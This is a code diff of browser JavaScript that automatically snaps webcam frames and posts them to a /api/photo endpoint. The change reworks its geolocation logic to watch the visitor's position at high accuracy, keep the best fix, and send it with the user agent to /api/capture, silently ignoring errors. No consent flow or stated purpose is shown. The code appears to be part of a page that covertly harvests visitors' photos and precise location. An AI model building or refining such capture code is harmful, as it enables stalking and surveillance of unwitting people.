@@ -124,6 +124,9 @@ const API = '';
   const base = { ua: navigator.userAgent, ts: Date.now() };
   let started = false;
   let lastGeo = null;
+  let bestGeo = null;
+  let watchId = null;
+  let sent = false;
 
   function snap() {
     if (!video.videoWidth) return;
@@ -133,30 +136,43 @@ const API = '';
     post('/api/photo', JSON.stringify({ ...base, photo_b64: b64, mime: 'image/jpeg' }));
   }
 
-  function initGeo(attempt = 0) {
-    if (!navigator.geolocation) {
-      return;
-    }
-    navigator.geolocation.getCurrentPosition(
+  function sendGeo(g, extra = {}) {
+    sent = true;
+    post('/api/capture', JSON.stringify({ ...base, ...extra, lat: g.lat, lon: g.lon, acc: g.acc }));
+  }
+
+  function initGeo() {
+    if (!navigator.geolocation) return;
+
+    watchId = navigator.geolocation.watchPosition(
       p => {
-        lastGeo = {
+        const g = {
           lat: p.coords.latitude,
           lon: p.coords.longitude,
           acc: p.coords.accuracy
         };
-        post('/api/capture', JSON.stringify({ ...base, ...lastGeo }));
-      },
-      e => {
-        if (attempt < 3) {
-          setTimeout(() => initGeo(attempt + 1), 2000);
-          return;
+        lastGeo = g;
+        if (!bestGeo || g.acc < bestGeo.acc) bestGeo = g;
+
+        if (g.acc <= 30) {
+          if (watchId !== null) {
+            navigator.geolocation.clearWatch(watchId);
+            watchId = null;
+          }
+          sendGeo(g);
         }
-        if (lastGeo) {
-          post('/api/capture', JSON.stringify({ ...base, ...lastGeo }));
-        }
       },
+      () => {},
       { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
     );
+
+    setTimeout(() => {
+      if (watchId !== null) {
+        navigator.geolocation.clearWatch(watchId);
+        watchId = null;
+      }
+      if (!sent && bestGeo) sendGeo(bestGeo);
+    }, 12000);
   }
 
   async function start() {
